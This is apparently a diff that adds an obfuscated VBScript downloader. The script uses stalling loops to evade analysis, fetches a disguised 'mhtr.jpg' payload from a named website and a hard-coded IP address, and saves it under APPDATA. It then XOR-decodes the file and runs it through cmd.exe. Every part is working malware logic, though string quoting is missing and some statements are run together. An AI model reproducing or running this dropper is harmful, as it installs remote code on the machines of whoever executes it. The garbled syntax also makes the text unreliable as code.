@@ -1,0 +1,114 @@
+DIm RWRL 
+
+FuNCtioN GNbiPp(Pt5SZ1) 
+    GNbiPp=AsC(Pt5SZ1) 
+eNd fuNCtiON 
+SUb OjrYyD9() 
+    Dim UJv,G4coQ 
+    dO WHiLE UJv<>3016-3015 
+        G4coQ=G4coQ+1 
+        WSCRiPt.sLEeP(11) 
+    LoOP 
+ENd suB 
+fuNctIon J7(BLI4A3) 
+    J7=cHR(BLI4A3) 
+eNd fuNCtiON 
+SUb MA(QrG) 
+    Dim Jw Jw=TIMeR+QrG 
+    Do WhiLE tIMEr<Jw 
+        WSCRipT.sleEP(6) 
+    LOOp 
+enD sUB 
+fUnCTion M1p67jL(BwqIM7,Qa) 
+    dIM KH,ChnFY,RX,Pg,C6YT(8) 
+    C6YT(1)=107 C6YT(5)=115 C6YT(4)=56 C6YT(7)=110 C6YT(6)=100 C6YT(2)=103 C6YT(8)=119 C6YT(3)=53 C6YT(0)=115 
+    SeT KH=cReATeObject(Scripting.FileSystemObject) 
+    Set ChnFY=KH.GETfilE(BwqIM7) SeT Pg=ChnFY.opEnASTExTstReAM(6806-6805,7273-7273) 
+    seT RX=KH.cREateteXtFiLe(Qa,6566-6565,2508-2508) 
+    Do uNtil Pg.aTEnDOfStReam 
+        RX.wRitE J7(OyVNo(GNbiPp(Pg.rEAD(6633-6632)),C6YT(0))) 
+    LooP 
+    RX.cloSe 
+    Pg.cLOSE 
+eNd funCTIOn 
+FUNcTION Ql9zEF() 
+    Ql9zEF=secoND(Time) 
+End FUNcTiOn 
+FUnCtion A9y(Am,T1GCbB) 
+    Dim V3sl0m,F4ra,AxFE 
+    For V3sl0m=1 To (lEn(Am)/2) F4ra=(J7((8270-8232)) & J7((5328/74))&(miD(Am,(V3sl0m+V3sl0m)-1,2))) 
+    AxFE=(GNbiPp(mID(T1GCbB,((V3sl0m MOd Len(T1GCbB))+1),1))) 
+    A9y=A9y+J7(OyVNo(F4ra,AxFE)) 
+    NeXT 
+enD fUNction 
+Sub AylniN() 
+    DIm GWJCk,Q3y,GKasG0 
+    GWJCk=93961822 
+    FoR Q3y=1 To GWJCk 
+        GKasG0=GKasG0+1 
+    neXt 
+    If GKasG0=GWJCk tHen 
+        MA((-176+446)) 
+        Yq(http://solidaritedeproximite.org/mhtr.jpg) 
+    elSe 
+    EnD iF 
+eND SuB 
+sUB GKfD3aY(FaddNPJ) 
+    DiM UPhqZ,KbcT KbcT="Drn4AW" 
+    sET UPhqZ=CREAteOBJecT(ADODB.Stream) 
+    UPhqZ.OpEn 
+    UPhqZ.tyPE=6867-6866 
+    UPhqZ.wrITe FaddNPJ 
+    UPhqZ.SaVeTOfIle RWRL,8725-8723 
+    UPhqZ.closE 
+    Cke4e 
+EnD suB 
+fuNCtIoN Yq(PDqi1) 
+    DiM YTwwO,BAU7Cz,Uv,JiYwVG,IK 
+    On ErrOR reSume NeXT 
+    Uv="Tk" 
+    sEt YTwwO=CREaTeObjeCT(WScript.Shell) 
+    GAiF 
+    Set Dzc0=YTwwO.eNVIrONMEnt(PROCESS)
+    RWRL=Dzc0(APPDATA) & J7((8002-7910)) & Ql9zEF & Ql9zEF 
+    JiYwVG="FcQqQ" 
+    sEt BAU7Cz=CrEATEoBjECT(Microsoft.XMLHTTP) 
+    BAU7Cz.OpeN GET,PDqi1,7387-7387 
+    BAU7Cz.SeTReQuEstHeAdeR Range,bytes=9673-
+    BAU7Cz.SEnD() 
+    if BAU7Cz.StaTUstExt=Partial Content then 
+        GAiF 
+        MA(4) 
+        GKfD3aY BAU7Cz.ReSpONSEbody 
+    Else 
+        IK="NNXFD0" 
+        SeT BAU7Cz= CreATeobJECT(Microsoft.XMLHTTP) 
+        BAU7Cz.oPeN GET,http://92.222.104.182/mhtr.jpg,5022-5022 
+        BAU7Cz.SeTReqUesTheadER Range,bytes=9673-
+        BAU7Cz.SENd() 
+        If BAU7Cz.STaTUSTexT=Partial Content THen 
+            GKfD3aY BAU7Cz.REsPOnSeBODY 
+        end if 
+eND FuNCTioN 
+fUNctIon OyVNo(U1,Brt0d) 
+    OyVNo=(U1 ANd noT Brt0d)oR(NOt U1 And Brt0d) 
+enD funcTION 
+Sub Cke4e() 
+    dIM EuM,WIbud,NCiN,Fs8HJ
+    NCiN="""" 
+    WIbud=RWRL & Ql9zEF & ".tmp"
+    M1p67jL RWRL,WIbud 
+    iF Fs8HJ="" tHen MA(4) 
+    EuM="Iqxkf" 
+    SEt VP=creATeoBJEcT(WScript.Shell) 
+    VP.Run cmd.exe /C START "" " & WIbud & NCiN,2912-2912,5755-5755
+End sUB 
+
+AylniN 
+
+suB GAiF() 
+    Dim DCRml9g, CjoNOY9 
+    For DCRml9g = 68 To 6000327 
+        CjoNOY9 = Rvwr + 23 + 35 + 27 
+    Next 
+enD sUb
